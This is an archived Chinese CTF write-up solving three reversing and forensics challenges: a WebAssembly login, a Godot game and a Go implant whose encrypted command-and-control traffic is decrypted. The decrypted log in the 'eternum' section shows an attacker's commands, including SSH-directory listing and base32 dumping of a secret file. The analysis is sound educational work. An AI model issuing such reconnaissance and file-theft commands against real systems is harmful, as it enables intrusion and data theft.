@@ -1,0 +1,429 @@
+---
+title: 长城杯2025
+author: mxym
+blog_name: mxymの小窝
+blog_url: https://mxym.github.io/
+source_url: https://mxym.github.io/posts/ccb2025
+published_at: '2025-12-31'
+archived_at: '2027-01-01'
+category: 10-ctf-writeups
+tags: []
+summary: 长城杯初赛部分wp
+license: 版权归原作者所有
+content_hash: sha256:589d06c26c235e6bf2f4de1218ac7dba0583b3670822404ff9b71582deea34a2
+---
+
+> **原文标题**：长城杯2025
+> **作者 / 博客**：mxym（[mxymの小窝](https://mxym.github.io/)）
+> **原文链接**：<https://mxym.github.io/posts/ccb2025>
+> **发布日期**：2025-12-31 ｜ **归档日期**：2027-01-01
+> **版权声明**：本文归档仅用于网络安全技术学习与防原链接失效备份，版权归原作者所有。如原作者不希望被收录，请提交 Issue，我们将第一时间移除。
+
+---
+
+4076 字
+
+20 分钟
+
+长城杯2025
+
+2025-12-31
+
+[未分类](/archive/?uncategorized=true)
+
+[长城杯](/archive/?tag=%E9%95%BF%E5%9F%8E%E6%9D%AF)
+/
+  [CTF](/archive/?tag=CTF)
+/
+  [godot](/archive/?tag=godot)
+/
+  [go](/archive/?tag=go)
+/
+  [unicorn](/archive/?tag=unicorn)
+/
+  [risc-v](/archive/?tag=risc-v)
+
+## wasm-login
+
+某人本想在2025年12月第三个周末爆肝一个web安全登录demo，结果不仅搞到周一凌晨，他自己还忘了成功登录时的时间戳了，你能帮他找回来吗？
+
+提交格式为flag{时间戳正确时的check值}。是一个大括号内为一个32位长的小写十六进制字符串。
+
+看index
+
+```
+        // 模拟服务器请求        function simulateServerRequest(data) {          return new Promise(resolve => {            // 模拟网络延迟            setTimeout(() => {              // 实际应用中这里应该是真实的 API 请求              // 这里仅作演示，使用本地判断              const check = CryptoJS.MD5(JSON.stringify(data)).toString(CryptoJS.enc.Hex);              if (check.startsWith("ccaf33e3512e31f3")){                resolve({ success: true });              }else{                resolve({ success: false });              }            }, 1000);          });        }
+```
+
+题目给了release.wasm.map
+
+```
+"password":"${encodedPassword}\
+4. 使用HMAC-SHA256进行签名 * 5. 返回最终的JSON字符串*/export function authenticate(username: string, password: string): string {  // 1. Base64编码密码  const encodedPassword = encode(stringToUint8Array(password));  //console.log(encodedPassword);  // 2. 获取当前时间戳（毫秒）  const timestamp = Date.now().toString();  //console.log(timestamp);  // 3. 构建原始JSON消息  const message = `{"username":"${username}","password":"${encodedPassword}"}`;  //console.log(message);  // 4. 使用HMAC-SHA256签名  const signature = signMessage(message, timestamp);  //console.log(signature);  // 5. 构建最终的JSON消息  const finalMessage = `{"username":"${username}","password":"${encodedPassword}",\
+```
+
+ghidra分析
+
+```
+undefined4 export::authenticate(undefined4 param1,undefined4 param2)
+{  undefined4 uVar1;  undefined4 local_8;  undefined4 local_4;
+  if (0x12ef < (int)&local_8) {    local_8 = param1;    local_4 = param2;    uVar1 = unnamed_function_34(param1,param2);    return uVar1;  }  import::env::abort(&DAT_ram_00009310,&DAT_ram_00009340,1,1);  do {    halt_trap();  } while( true );}
+```
+
+题目自定义了base64表
+
+```
+ator@lazy//  const ALPHA = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";const ALPHA = "NhR4UJ+z5qFGiTCaAIDYwZ0dLl6PEXKgostxuMv8rHBp3n9emjQf1cWb2/VkS7yO";   /**    * Encode Uint8Array as a base64 string.    * @param bytes Byte array of type Uint8Array.    */
+```
+
+分析sha256部分
+
+```
+ const signatureBytes = hmacSHA256(secretBytes,messageBytes);\n  \n  return encode(ArrayBufferToUint8Array(signatureBytes));\n}    \n\n// 实现 HMAC-SHA256 函数\nfunction hmacSHA256(key: ArrayBuffer, message: ArrayBuffer): ArrayBuffer {\n  const blockSize = 64; // SHA256 的块大小为 64 字节\n\n  // 填充密钥\n  const keyPtr = changetype<usize>(key);\n  const paddedKey = new ArrayBuffer(blockSize);\n  const paddedKeyPtr = changetype<usize>(paddedKey);\n  if (key.byteLength > blockSize) {\n    // 如果密钥长度超过块大小，对密钥进行哈希处理\n      init();\n      update(keyPtr, key.byteLength);\n      final(paddedKeyPtr);\n  }else{\n    // 填充密钥到块大小\n      memory.copy(paddedKeyPtr, keyPtr, key.byteLength);\n      fill(paddedKeyPtr + key.byteLength, 0, blockSize - key.byteLength)\n  }\n  //console.log(ArrayBufferToUint8Array(paddedKey).toString());\n\n  // 计算 ipad 和 opad\n  const ipad = new ArrayBuffer(blockSize);\n  const opad = new ArrayBuffer(blockSize);\n  const ipadPtr = changetype<usize>(ipad);\n  const opadPtr = changetype<usize>(opad);\n  for (let i = 0; i < blockSize; i++) {\n      store<u8>(ipadPtr + i , load<u8>(paddedKey
+```
+
+也有魔改，分析可以看到xor常量改了，拼接顺序也改了
+
+```
+load<u8>(paddedKeyPtr + i) ^ 0x76);      store<u8>(opadPtr + i , load<u8>(paddedKeyPtr + i) ^ 0x3C);
+```
+
+写爆破脚本
+
+2025年12月第三个周末到周一凌晨
+
+先猜猜是不是凌晨
+
+```
+import hashlibfrom datetime import datetime, timezone, timedelta
+ALPHA = "NhR4UJ+z5qFGiTCaAIDYwZ0dLl6PEXKgostxuMv8rHBp3n9emjQf1cWb2/VkS7yO"PAD = "="def b64_custom(data: bytes) -> str:    out = []    i = 0    n = len(data)    while i + 2 < n:        v = (data[i] << 16) | (data[i+1] << 8) | data[i+2]        out.append(ALPHA[(v >> 18) & 63])        out.append(ALPHA[(v >> 12) & 63])        out.append(ALPHA[(v >> 6) & 63])        out.append(ALPHA[v & 63])        i += 3    rem = n - i    if rem == 1:        v = data[i] << 16        out.append(ALPHA[(v >> 18) & 63])        out.append(ALPHA[(v >> 12) & 63])        out.append(PAD)        out.append(PAD)    elif rem == 2:        v = (data[i] << 16) | (data[i+1] << 8)        out.append(ALPHA[(v >> 18) & 63])        out.append(ALPHA[(v >> 12) & 63])        out.append(ALPHA[(v >> 6) & 63])        out.append(PAD)    return "".join(out)
+def sha256(x: bytes) -> bytes:    return hashlib.sha256(x).digest()
+def weird_hmac_sha256(key: bytes, msg: bytes) -> bytes:    block = 64    if len(key) > block:        key = sha256(key)    key = key.ljust(block, b"\x00")
+    ipad = bytes([b ^ 0x76 for b in key])  # 注意：0x76    opad = bytes([b ^ 0x3C for b in key])  # 注意：0x3C
+    inner = sha256(ipad + msg)    outer = sha256(inner + opad)    return outerdef authenticate(username: str, password: str, ts_ms: int) -> str:    # WASM: stringToUint8Array(password) => 逐字符取 charCode（这里 password=admin 是 ASCII）    encoded_pw = b64_custom(password.encode("ascii"))    message = f'{{"username":"{username}","password":"{encoded_pw}"}}'    signature_bytes = weird_hmac_sha256(str(ts_ms).encode("utf-8"), message.encode("utf-8"))    signature = b64_custom(signature_bytes)    final_message = f'{{"username":"{username}","password":"{encoded_pw}","signature":"{signature}"}}'    return final_messagedef md5_hex(s: str) -> str:    return hashlib.md5(s.encode("utf-8")).hexdigest()
+def main():    username = "admin"    password = "admin"    target_prefix = "ccaf33e3512e31f3"    tz8 = timezone(timedelta(hours=8))    start = int(datetime(2025, 12, 22, 0, 0, 0, tzinfo=tz8).timestamp() * 1000)    end   = int(datetime(2025, 12, 22,  6, 0, 0, tzinfo=tz8).timestamp() * 1000)    for ts in range(start, end + 1):        fm = authenticate(username, password, ts)        h = md5_hex(fm)        if h.startswith(target_prefix):            print("FOUND!")            print("timestamp:", ts)            print("md5:", h)            print("final_message:", fm)            break
+if __name__ == "__main__":    main()
+```
+
+```
+FOUND!timestamp: 1766334550699md5: ccaf33e3512e31f36228f0b97ccbc8f1final_message: {"username":"admin","password":"L0In602=","signature":"LxZiwA05Y9h7wX1CI0gUitOE2LBy9y8McoBqWgKIdDo="}
+```
+
+## babygame
+
+看打开页面有godot，搜索有现成工具了 godot re tool
+
+先看这里
+
+```
+[gd_scene load_steps=2 format=3 uid="uid://dkq0of6k4nvab"]
+[ext_resource type="Script" uid="uid://dguwugfoefc7s" path="res://scripts/flag.gd" id="1"]
+[node name="Flag" type="CenterContainer"]anchor_right = 1.0anchor_bottom = 1.0grow_horizontal = 2grow_vertical = 2script = ExtResource("1")
+[node name="PanelContainer" type="PanelContainer" parent="."]layout_mode = 2
+[node name="VBoxContainer" type="VBoxContainer" parent="PanelContainer"]layout_mode = 2
+[node name="Label" type="Label" parent="PanelContainer/VBoxContainer"]layout_mode = 2theme_override_font_sizes/font_size = 32text = "Please input your flag:"
+[node name="FlagTextEdit" type="TextEdit" parent="PanelContainer/VBoxContainer"]custom_minimum_size = Vector2(800, 42)layout_mode = 2theme_override_font_sizes/font_size = 32
+[node name="Label2" type="Label" parent="PanelContainer/VBoxContainer"]visible = falselayout_mode = 2theme_override_colors/font_color = Color(0.886275, 0.937255, 0.478431, 1)theme_override_font_sizes/font_size = 24text = "you are great~!"
+[node name="HBoxContainer" type="HBoxContainer" parent="PanelContainer/VBoxContainer"]layout_mode = 2size_flags_horizontal = 4
+[node name="Button" type="Button" parent="PanelContainer/VBoxContainer/HBoxContainer"]custom_minimum_size = Vector2(100, 42)layout_mode = 2theme_override_font_sizes/font_size = 24text = "Submit"
+[node name="Button2" type="Button" parent="PanelContainer/VBoxContainer/HBoxContainer"]custom_minimum_size = Vector2(100, 42)layout_mode = 2theme_override_font_sizes/font_size = 24text = "Back"
+[connection signal="ready" from="." to="." method="_on_ready"][connection signal="pressed" from="PanelContainer/VBoxContainer/HBoxContainer/Button" to="." method="submit"][connection signal="pressed" from="PanelContainer/VBoxContainer/HBoxContainer/Button2" to="." method="back"]
+```
+
+看flag.gdc
+
+```
+extends CenterContainer
+@onready var flagTextEdit: Node = $PanelContainer / VBoxContainer / FlagTextEdit@onready var label2: Node = $PanelContainer / VBoxContainer / Label2
+static var key = "FanAglFanAglOoO!"var data = ""
+func _on_ready() -> void :    Flag.hide()
+func get_key() -> String:    return key
+func submit() -> void :    data = flagTextEdit.text
+    var aes = AESContext.new()    aes.start(AESContext.MODE_ECB_ENCRYPT, key.to_utf8_buffer())    var encrypted = aes.update(data.to_utf8_buffer())    aes.finish()
+    if encrypted.hex_encode() == "d458af702a680ae4d089ce32fc39945d":        label2.show()    else:        label2.hide()
+func back() -> void :    get_tree().change_scene_to_file("res://scenes/menu.tscn")
+```
+
+key其实通关也会弹，开始还以为直接给flag哈哈
+
+还有个运行时改key
+
+```
+extends Node
+@onready var fan = $"../Fan"
+var score = 0
+func add_point():    score += 1    if score == 1:        Flag.key = Flag.key.replace("A", "B")        fan.visible = true
+```
+
+![image-20251228120725539](./images/01.webp)
+
+套上flag{}就行,图片是解密网站截图而已
+
+## eternum
+
+upx脱壳
+
+GoReSym恢复符号
+
+函数名都被混淆了，
+
+跟进发现这里应该是主要处理部分
+
+```
+__int64 __fastcall iupHvc2q4__ptr_H1eV17y_Run(){  _QWORD *v0; // rax  __int64 result; // rax  _QWORD *v2; // rax  _QWORD *v3; // rcx  _QWORD *v4; // r11  _QWORD *v5; // rax  _QWORD *v6; // rcx  _QWORD *v7; // r11  _QWORD *v8; // [rsp+8h] [rbp+8h]
+  v8 = v0;  if ( *v0 || (result = iupHvc2q4__ptr_H1eV17y_Connect()) == 0 )  {    result = iupHvc2q4__ptr_H1eV17y_o6wghH0urlbA();    if ( !result )    {      v2 = (_QWORD *)runtime_newobject();      *v2 = iupHvc2q4__ptr_H1eV17y_Run_gowrap1;      if ( dword_9CB880 )      {        v2 = (_QWORD *)runtime_gcWriteBarrier1();        v3 = v8;        *v4 = v8;      }      else      {        v3 = v8;      }      v2[1] = v3;      runtime_newproc();      v5 = (_QWORD *)runtime_newobject();      *v5 = iupHvc2q4__ptr_H1eV17y_Run_gowrap2;      if ( dword_9CB880 )      {        v5 = (_QWORD *)runtime_gcWriteBarrier1();        v6 = v8;        *v7 = v8;      }      else      {        v6 = v8;      }      v5[1] = v6;      runtime_newproc();      (*(void (**)(void))(v8[4] + 32LL))();      runtime_chanrecv1_0();      return 0;    }  }  return result;}
+```
+
+AES解密特征
+
+```
+__int64 __fastcall iupHvc2q4_P3xHxov3(__int64 a1, __int64 a2, __int64 a3, unsigned __int64 a4){  __int64 v4; // rax  __int64 v5; // rbx  __int128 v6; // xmm15  __int64 v7; // rcx  __int64 v8; // rax  __int64 v9; // rcx  __int64 v10; // rax  __int64 v12; // [rsp+68h] [rbp-18h]  __int64 v13; // [rsp+88h] [rbp+8h]
+  v13 = v4;  SoyKwS7R_JabRj3ChL();  if ( v7 )    return 0;  v8 = HpkfE6vaP2b_EojfYcyL();  if ( v9 )    return 0;  v12 = v8;  v10 = (*(__int64 (**)(void))(v8 + 24))();  if ( v10 > v5 )  {    wnHD_M_PzeouNSB873g();    return 0;  }  else  {    if ( v10 > a4 )      runtime_panicSliceAcap();    return (*(__int64 (__fastcall **)(_QWORD, __int64, __int64, _QWORD, __int64, unsigned __int64, __int64, __int64, unsigned __int64, _QWORD, _QWORD, _QWORD))(v12 + 32))(             0,             v13,             v13 + (v10 & ((__int64)(v10 - a4) >> 63)),             0,             v10,             a4,             v13 + (v10 & ((__int64)(v10 - a4) >> 63)),             v5 - v10,             a4 - v10,             v6,             *((_QWORD *)&v6 + 1),             0);  }}
+```
+
+```
+   v10 = off_99B220;    iupHvc2q4_P3xHxov3();
+```
+
+v10应该是密钥
+
+```
+.noptrdata:000000000098F740 aXfqgcvjrowp5tu db 'xfqGcVjrOWp5tUGCPFQq448nPDjILTe7',0.noptrdata:000000000098F740                                         ; DATA XREF: .data:off_99B220↓o
+```
+
+可以直接解密流量了
+
+```
+import structfrom scapy.all import *from Crypto.Cipher import AES
+KEY = b"xfqGcVjrOWp5tUGCPFQq448nPDjILTe7"PCAP_FILE = "tcp.pcap"
+
+def try_decrypt(nonce, ciphertext):    try:        cipher = AES.new(KEY, AES.MODE_GCM, nonce=nonce)        plaintext = cipher.decrypt(ciphertext)        return plaintext    except Exception:        return None
+
+def main():    packets = rdpcap(PCAP_FILE)    full_stream = b""    for pkt in packets:        if TCP in pkt and Raw in pkt:            full_stream += pkt[Raw].load    found_any = False    i = 0    while i < len(full_stream) - 16:        try:            length_bytes = full_stream[i: i + 4]            packet_len = struct.unpack(">I", length_bytes)[0]            if 12 <= packet_len <= 1048576:                if i + 4 + packet_len <= len(full_stream):                    payload = full_stream[i + 4: i + 4 + packet_len]                    nonce = payload[:12]                    ciphertext = payload[12:]                    plaintext = try_decrypt(nonce, ciphertext)                    if plaintext:                        print(f"    Length: {packet_len}")                        print("-" * 40)                        try:                            print(plaintext.decode('utf-8'))                        except:                            print(plaintext)
+                        print("-" * 40)                        i += 4 + packet_len                        continue        except Exception:            pass        i += 1
+
+if __name__ == "__main__":    main()
+```
+
+```
+    Length: 52----------------------------------------b'(\xb5/\xfd\x04\x00Y\x00\x00\x08\x04\x12\x07\n\x05viper;#\xc2\xa7\xec\xc1\xe8\xe3\x8e{A\xf5\xce\xaa5K\x8c\x8a^\x84'----------------------------------------    Length: 51----------------------------------------b'(\xb5/\xfd\x04\x00Q\x00\x00\x12\x08\n\x06whoami\xe7\\<a\xc6\xd3B<\xb7\x11y\xd5c7\xc9p\xec\xa0\xca\x90'----------------------------------------    Length: 52----------------------------------------b'(\xb5/\xfd\x04\x00Y\x00\x00\x08\x01\x12\x07\x12\x05root\n\x0b\x93a\xb4\x19\xa3\xfam\x1b(\xad\x9a\xfb\xa7\xea\x17;\xa6U\xc6'----------------------------------------    Length: 47----------------------------------------b'(\xb5/\xfd\x04\x001\x00\x00\x12\x04\n\x02id\xb7P\x91*\xf7\x7f\xb4\x1e\x1c2\xc5\xca\xea\xd7U\xd7\xea\xc0P\xda'----------------------------------------    Length: 86----------------------------------------b"(\xb5/\xfd\x04\x00i\x01\x00\x08\x01\x12)\x12'uid=0(root) gid=0(root) groups=0(root)\n\x8ac\x06@\xca\xa3\xd1\xb5~\xb8k\xc7\x86V\xe2\x94keCz"----------------------------------------    Length: 49----------------------------------------b'(\xb5/\xfd\x04\x00A\x00\x00\x12\x06\n\x04ls /\x83\xf0Q<\x9f,"j\xad\x91\xbcE\xc8\xa4\xe4\\\xa2w\x80\x01'----------------------------------------    Length: 167----------------------------------------b'(\xb5/\xfd\x04\x00\xf1\x03\x00\x08\x01\x12z\x12xbin\nboot\ncdrom\ndev\netc\nhome\nlib\nlib32\nlib64\nlibx32\nlost+found\nmedia\nmnt\nopt\nproc\nroot\nrun\nsbin\nsnap\nsrv\nsys\ntmp\nusr\nvar\nb\xd5\xdf$\xdf\xc1\xe5D\x13\xcc\x14\x92\x86ZZ\x8e\xa7\xde\x92\x1d'----------------------------------------    Length: 52----------------------------------------b'(\xb5/\xfd\x04\x00Y\x00\x00\x12\t\n\x07ls .ssh\x1aS\x9a\xf1[d\xb7XA\xb7\x0f(c\x99\x02\xdc\xde\x89vm'----------------------------------------    Length: 63----------------------------------------b'(\xb5/\xfd\x04\x00\xb1\x00\x00\x08\x01\x12\x12\x12\x10authorized_keys\n;\xa9\x16\x86\xcf\xcc\xde\x0e\xe8\xdf\xee<\xee\x1b\xb8\xb4P\xb7\xf3D'----------------------------------------    Length: 52----------------------------------------b'(\xb5/\xfd\x04\x00Y\x00\x00\x12\t\n\x07ls /varl\xdb\xd8\xe3\xbb\xca\xa6\x893U\x06O\xd0W\xf9\xc6\xd9\x0c\x05\xde'----------------------------------------    Length: 114----------------------------------------b"(\xb5/\xfd\x04\x00I\x02\x00\x08\x01\x12E\x12Cbackups\ncache\ncrash\nlib\nlocal\nlock\nlog\nmail\nopt\nrun\nsnap\nspool\ntmp\n\xf4RY'!\xea\x94q\xfc\xcf\xc3\xe5\xfb\x06\x8e\xda\x05WV3"----------------------------------------    Length: 56----------------------------------------b'(\xb5/\xfd\x04\x00y\x00\x00\x12\r\n\x0bls /var/opt\xdd\xe3,Q{k\xe3\xf6\xe8tI`\xdf\x0b\x1f\xca\xc41\x96\x03'----------------------------------------    Length: 54----------------------------------------b"(\xb5/\xfd\x04\x00i\x00\x00\x08\x01\x12\t\x12\x07secret\n\xe7W\x0f\x02\x12\xba\x88\x8ef'x\x9eW5\xc2?w\xe2\x9b\x04"----------------------------------------    Length: 63----------------------------------------b'(\xb5/\xfd\x04\x00\xb1\x00\x00\x12\x14\n\x12base32 /var/opt/s*/\xf2\xa9\xf1\xbc#qD\xbcnz\x9e\xfa\n\x9b\xa6\xf5>\xea\xc8'----------------------------------------    Length: 120----------------------------------------b'(\xb5/\xfd\x04\x00y\x02\x00\x08\x01\x12K\x12IMZWGCZ33MI3WGNJYG4YDALJSMIYDCLJUMRSDILJYGUZDMLLBGRQTIN3BGY2WCMLBHF6QU===\n\xa1o\xf2\x12\xf2LB\x0bg2\xfb\xa3\xfdQq\xe3\xd6\xb5=\xe5'----------------------------------------    Length: 48----------------------------------------b"(\xb5/\xfd\x04\x009\x00\x00\x12\x05\n\x03pwd\xf1\xc8ppj|s\xf4\xff\xeb\xf0Q\\\xb8q'\x105\xb10"----------------------------------------    Length: 53----------------------------------------b'(\xb5/\xfd\x04\x00a\x00\x00\x08\x01\x12\x08\x12\x06/root\n\xd7cO\xe23q\xc0\xa91\x11\xca\xbe\xb99Q\xe0\xdb&\xff7'----------------------------------------    Length: 53----------------------------------------b'(\xb5/\xfd\x04\x00a\x00\x00\x12\n\n\x08uname -aQ\xd5L\x80\x93\xc0\x03\xdaCm\xcfi\xca\xcc\x08)\xa0.\xb1\xe8'----------------------------------------    Length: 154----------------------------------------b'(\xb5/\xfd\x04\x00\x89\x03\x00\x08\x01\x12m\x12kLinux viper 5.15.0-157-generic #167-Ubuntu SMP Wed Sep 17 21:35:53 UTC 2025 x86_64 x86_64 x86_64 GNU/Linux\n\x02\x90\x08\xccB-\xea3\xc5\xb9B\xadz\x08\x89\xbf\x96\xc6+D'----------------------------------------    Length: 55----------------------------------------b'(\xb5/\xfd\x04\x00q\x00\x00\x12\x0c\n\npython3 -vK\x06o\x1f.Dj>\x8f\xaa\x0c\xcb\xab5\xb73\x0c4O\x1e'----------------------------------------    Length: 2048----------------------------------------b'(\xb5/\xfddy1\xb5>\x00\x92\xba\xa63\x80)\rh\x80\x01\x06\x18`\x80\xd9H\x88\x11\xe9\xfd\xf5\xfd\xcb\xdf\xe8)\xd3\xe7\xf7>\x95\xecW[\xed\xba\xdc\x04\xd9{\xd3\xa6\xa4\xcc\x9d"\xd0\xa7\xdc\xaa\xc6s\x95M\x04\n\x9ftS\xf9\x1cY\xaa\xf8\xe5\x0c\xf2\x84\x84pz\xc2\xf1[\x8a\xc6\xf7\xef\x86X7{\xac\x15c\r\xd2\xab\xe3\xfbF\xc9PT\xfc\xcd\xb0\xe2\xcbsz\x1c\xd1\xd5\xc6\x84h"@\xeb\xc5\xb8o\xf5\xe3\xe8}c\xbfoL\x86\x82\xb1I7\xb5\x11\xfcM\x19c\xfa[\xb1\xb8N\xbd\xc2ISh\x9b\xc6\xb7\x9cF,\xbc\x9e\xbd\xabk\x1c2\x0e#\xa6\xa8\xd4+T\xfcr\xa6x\xd4u-\x19\n\xe55\xbfV\xb1\xa5\xc7\xb9\xb1\xab\x8c-\xe5b\xfdmc\xb7\xc8\xd8\xb9\xf0\xe7h\xe3S\x13\xc7\x0bv[\xe4\xc2\x02\xba\xa5\x16\xb9\xf0\x82\xa0\x90\xb0\x1e\xbb|\x9d\x10\x8b\xf2(\x0c\x93\t\x12,\x88\x90\x05\x9c\xc7\xa1q\x1c\x1e&\x17\x1e\xcd\xd2\xe4\x83\xc9\xc9:\x90\x0b\x8f\xb5"\x90\r\xa3,\x8c\xe2\xa4\x03\xc5\xc3\xd2<\x8fG\xda\xc6\x89\x9c\xc8\xa4\x9bb\xeccC\xa8\x13\\\xf5\xbb\xd5\xf6\xd9\x17\xe5\x8a\xfb\x98jZ=\xda8~\xeb\x89D\xbaH\xac=Kz\x1a\x9a\xb6\x087\xaa\xa4,\xf6k\\\xd8\x91D\xd2(\xf6\x84k\'\xae\xfb\xe3>\xc4\xee%\xf6_7\x89\xc4D\x14\xc7oA\x1c\'\x02Y\x9c\x08\xbc\x9ez\xa8L\x13\xe8\x8faQ\x1e\xe5\xc1\xb0M\xa5\xb8\xffXY\xd8\x13\x8eu,%\xf5Pi\xbcs\xe4\xb4\xb5\xc3\x15\xfb\xdbF\x8erz\x1cE\x07\x9cB\xed&\xdfI\'M!\xc3>{\xc6u+\xa7\xc7\xee\xdb::P<,\x0e\xd4\xb0\xcf\xce\x1e\xfa\xf0n\x1a\xc8\xd3$L\xa4q\xdc\xb7\x13\xf5\n%\x0c\xe4i\x98\xbf\xe6o\xeb\\7\xe6l\xc3\xeb\xfb\xeb{\xf7>\xfb\xa2L{\x9e\xa6A\xca\x1a\xa4\r\xd2\xe6\xe6\x89\x9d=\x11&\xbd\xa5\x8b\xf4<\x0b\x14y\x9eFYWv\xfa\xb0l#=\x0f\xe4\x89$\x12Db\xc9\xd7\xb8\x91v\x83u\xac`[\xb4\xfa\x81\xc2\x1a\xde6\xea\xd6hd\xd5Q\xcao+\x01\xea\xdc\xa8[2\x14\x17\xf4\xa5\xdak\x95\xed\x82\xca\xc28\x0cMa\xec\xf91c\x0e\xc6\x96j\xda.\xc8\x98\xc3\xa7\xc7Q\xb7\xb7\x8e\x85Q\x9c\xd7\xd4_\xd0\x01\xb1sD\xb7\x1c\xc9\x88v+\xfeI7\x05y"\xa7\xc7\xce\xe9\xfb\xe3d(xq_b\x99\x04{C\xa7\x94G\xad\x9a\xa5\x8d\x13]\x9f\x1e\xbf\xa8\x13\x1e\x1aq\x19 P\x1a\xe9\xae\xae\x19HF6"\xddH=k\xf0;\xb6\xa0d$\xacX\x91\x8c\x84\xd8\xb1\xb7\x13\x1d%\x96\x1f\x1bV\x1cQ\x18\x10U\x10\x00 @\x82C\xa0\xe25\xa4\xd8\x8c@\x10\x80\x04\x80\x80\x00b\x08tH(fsJ;\xabn\xc8\xd5T\x13\xd3\xb2\x1bIj\x95xxo\xb5\x0b\xd4\x0eH\x9a\x8d\x7f\xb2\x8f\x16\t\xce\xd0\xc5\xdc\x97\xf5j\xa2G\xc8\xd5\xda\xd9\xa9\xe7"V\xc4K\x898r!q\xa3-\x8c\x9drB\xeb\x88P\xd8\xf1\x9e\xdf\r_\xd1\x9b\x80&n\xb9;\x98`7\xbd\x9b\x8c\x87\xdf\xc0Q~\xa3c\xc9\xed\xc7\xe6\xc2\x1c =\xa71\xa6\xd4\xba\xc1Pj\xc9\xf6\x86\xf1\x80\xd0\xf3\xb0i\xcf|\xfbV\x9b!r7j\xe9\xcb\xb0\x81d\xfd}[\x8by\xf7-\x1f6\xd3\xc2sP\xef\x94\xce\xbd\xb6\x91pB\xd8\xd5\xcb\x0f\x08<D\xd6&\x1c\xdb>\xe9\x83\xb7\x1b^q\xdc\xb6\x8b\x0e\xb62\x14\xaf`\x13\xcc\xbb\x03\x18u\xc5QH;\xe3\xf06%\xc9\xdd\xb7R\xce\xc6\xdc\x88&\x8b\xae\xca]\x88\xcc\xe7N\xc4\x9a \xd9\xc8\xf10\xe3\x84\x13"\x17\x91\x0f>\x9c\x00c\xee<[3F\x9f\x15\xb2\x0bK\xf0\x1aI\xf7\x96H?\x08\n$S\xd9R\xe3\xd4N\xae\xa6u\xe0Ul\x9d\x1f\xad\xad%4/_*\xee\xf4z3\xf9.\xa0\xa2R\x8f:\xa2\xa2\x032\x0b\xebO\xc7\x1ci\x19\t\xd56\x84sU\x97\x94\x9a\x97o^.\xfa* #P\x19\xd1\xb8\x7f\xf9^\x90Y\xf4\xcbH\x9b\xc4Iy\x05\xf1\xf4\xf5\xe0\xa1\xe1\xa3%X\x97\xd1\x0b\xc8\xfd\x14\xb5%\xd6\xf8$\xc3XM\xd2\x17\x0e\xe9\x86\xd5\xc2|\x9b#\x85;\xa7s\xd1\x05\xd0\xa4\xb0\x87\x95\xc7,8\xa6\x1e\xc1\x1f\x1c9@(\x8d\xe8vr\x8cT\xf5\xa4\xda\x19k^F,Xhc\x8f\x1c\xbf\x90 \xea$\xbep<m\x8b_\x7f\xaf\xcd\x05s--\xb6\xf3\xd4B\x03\xfb\xbf\xbb\x1b\xeb\r\x10\x1e\xaf`\xfa\x9c\xd7hV\x0b\x88T\xc3\x82\xf6\xfa\x81\xb4\xe0w\x08jE!\xf7>5\xb7?4\xe8|H\x13\x03\xfaBN\xa4[E$\xd5\xee;\xffX\x8dmA\xe0\xab2Q7\xe8kQ\x03\x86"\xecx\x8b\x1fH\x0c)p*\xc5\xba\x17\\\nbY\xb3\xb0\x9e\xdb\xdb\x8bdb \xfa~\x06\x11^r\xeda\xfc\xd0pO\xb1@$=\x8f8\x1f\xbd]7<X\x95G\x86o+\xee\xa3)%\x95\x94\xd7\xe6\xc7 t\x8c<*\x94\xf3\r.Pa\x1c\xa5:\x05u\xf4\xb9\xd2\x0e\xcd\xd1\x94N\xc6\xa0\xfcq\xc4\x816\x06\x86\xa0\x84\xf63h[T\x13c\x9d\xb1e\xc3d\xd6\xddf*t\xe07\xe0\xe7\xa3\xed#\x07\ti\x82B\xbc\xdc\xe8\x06\xfe|h\x8f\x9a\x8eC5\xdd\x1eN!\xbdSs\x151x\xe3\xc0\x13\xbe\xe1\xc4\xcdP\xf8\x01\xac\xb0\xc3\x9b&\xeb\x90\xaf\xd0yaa\xf4\xfb\x08\x01b\xa1\x02\x88\xa3\x83\xe5\xc4\xcd\xb1j\t\x01\xb9W>\xfdT#\xd0\x8d\x9eN\xb41\xd6G6X\x02\xd0\xac.\x94\xb0\xf1\xb4\xb5\x12#\xa4\xaa{\xc6;\xf3\x027\x8d\xc1\x02\x84\xec6e\x11"\xe8\xa4s\xe3\x9d\x89\x10#\x11O\x96`i\xe8\xa3\xc1\x89\xf5/\x06#\xe1\xa0e\xa0`\x03\x0e>\r\x85\xd2\x9d\x11\x89\xa8\xb8dK\xfc2\x84\xd8\xc9\x0f\xdb\xec\x84\t*\xf7\xb8\xbd\x11\x9b\xa3\xe9+\xa8C\xf1\x0b\x8d\xe0m@V\xb3\x1b\x0f/\xcf\xcd#\x90\x95\x03U\x9e\xbe\\\xa2\x8b\x987A\xbe\xbd\xc0\x88-\x87\xf8L}\xcc\xd0\xdc\x9b\x1e?\xd8\xae\x95\xa5\xdf\x15w\x05\x88m\x08\xa2\xc6\xc6\x0eq\xca\x9b\xa8\xbc\xc1\xe30*\xa2\xec\x7f\x90@\xdc\x0f\xe7\x8e\xc6+*\xdb\xd88\x9at\xfc\xb4P\xbc\xaeh\x19CG\xd5K6\x1b\xc7\x1b\xa8\xf8n\x13\xc6\xe9\x03\x8a\xc4\xf6\xc1\xd5\n\xff\x98\xce\xf1\xf7\x0c\r,7\x11\x87s\xcf\x03*\xcf\x8c\x0b\xc6\x14\x0b\xc3@\x10A\xe1\xe0\x1b\xb9\x1f-\xf4\xd4\xc0&[]\x04\xfd{\x925@\xc9&-\x91\xc1\x12\nx7\xf6\xb3\xd1\x0b\xad\x96\x8d\xe8\x9d\xc7!\xf6\x91\x8e\xb6 GF\x84*\x9f\xd2\xdd\x04\xdf\x08\x8d\xb3\xdf\x91ZD&\x91\xf9\x01\xc0]\x07\x10\x1e.\x18 \x958\xbe 